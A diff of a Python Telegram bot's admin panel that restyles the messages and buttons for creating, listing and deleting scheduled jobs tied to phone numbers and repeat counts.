-        return await cq.answer(sc("❌ ꜱᴛᴀᴛᴇ ʟᴏꜱᴛ, ꜱᴛᴀʀᴛ ᴀɢᴀɪɴ."), show_alert=True)
+        return await cq.answer("❌ ꜱᴛᴀᴛᴇ ʟᴏꜱᴛ, ꜱᴛᴀʀᴛ ᴀɢᴀɪɴ.", show_alert=True)
     await state.clear()
     data = load()
     job = {
@@ -1321,12 +1373,12 @@ async def sched_create(cq: types.CallbackQuery, state: FSMContext) -> None:
     }
     data["schedules"].append(job)
     save(data)
-    await cq.answer(sc("⏰ ᴊᴏʙ ᴀʀᴍᴇᴅ"))
+    await cq.answer("⏰ ᴊᴏʙ ᴀʀᴍᴇᴅ")
     await cq.message.edit_text(
         styled_box("ᴊᴏʙ ᴀʀᴍᴇᴅ", (
-            f"🏷 {esc(job['name'])}\n"
-            f"📞 <code>{esc(job['number'])}</code>\n"
-            f"🕐 {datetime.fromisoformat(job['time']):%d.%m %H:%M:%S}"), "clock"),
+            f"{pe('id')} {esc(job['name'])}\n"
+            f"{pe('mail')} <code>{esc(job['number'])}</code>\n"
+            f"{pe('clock')} {datetime.fromisoformat(job['time']):%d.%m %H:%M:%S}"), "clock"),
         reply_markup=back("admin:panel"), parse_mode=ParseMode.HTML)
 
 
@@ -1335,17 +1387,17 @@ async def cb_schedule_list(cq: types.CallbackQuery) -> None:
     data = load()
     jobs = [j for j in data.get("schedules", []) if j.get("status") == "pending"]
     if not jobs:
-        return await cq.answer(sc("❌ ɴᴏ ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ."), show_alert=True)
+        return await cq.answer("❌ ɴᴏ ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ.", show_alert=True)
     body = ""
     rows = []
     for j in jobs:
         left = max(0, int((datetime.fromisoformat(j["time"]) - datetime.now()).total_seconds()))
-        body += (f"🏷 {esc(j.get('name', '—'))}\n"
-                 f"📞 <code>{esc(j['number'])}</code> · 🔁 {j['count']}\n"
-                 f"⏳ {fmt_delay(left)}\n\n")
-        rows.append([(lbl(C_NO, f"ᴅᴇʟᴇᴛᴇ {j.get('name', j['id'])}"), f"sched:del:{j['id']}")])
-    rows.append([(lbl(C_NEUT, "ʙᴀᴄᴋ"), "admin:panel")])
-    await cq.message.edit_text(styled_box("ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ", body, "clock"),
+        body += (f"{pe('id')} {esc(j.get('name', '—'))}\n"
+                 f"{pe('mail')} <code>{esc(j['number'])}</code> · {pe('refresh')} {j['count']}\n"
+                 f"{pe('hourglass')} {fmt_delay(left)}\n\n")
+        rows.append([b(f"ᴅᴇʟᴇᴛᴇ {j.get('name', j['id'])}", f"sched:del:{j['id']}", D, "trash")])
+    rows.append([b("ʙᴀᴄᴋ", "admin:panel", P, "back")])
+    await cq.message.edit_text(styled_box("ᴘᴇɴᴅɪɴɢ ᴊᴏʙꜱ", body, "hourglass"),
                                reply_markup=kb(rows), parse_mode=ParseMode.HTML)
 
 
@@ -1355,7 +1407,7 @@ async def sched_del(cq: types.CallbackQuery) -> None:
     data = load()
     data["schedules"] = [j for j in data.get("schedules", []) if j["id"] != job_id]
     save(data)
-    await cq.answer(sc("🗑 ᴊᴏʙ ᴅᴇʟᴇᴛᴇᴅ"))
+    await cq.answer("🗑 ᴊᴏʙ ᴅᴇʟᴇᴛᴇᴅ")
     await cb_schedule_list(cq)
 
 
@@ -1383,7 +1435,7 @@ async def main() -> None:
     try:
         await bot.send_message(OWNER_ID, styled_box(
             "ᴇɴɢɪɴᴇ ᴏɴʟɪɴᴇ",
-            f"@{me.username} · {VERSION}\n📅 {sc('ꜱᴄʜᴇᴅᴜʟᴇʀ ʀᴜɴɴɪɴɢ')}", "rocket"))
+            f"@{me.username} · {VERSION}\n{pe('cal')} {sc('ꜱᴄʜᴇᴅᴜʟᴇʀ ʀᴜɴɴɪɴɢ')}", "rocket"))
     except Exception:
         pass
 
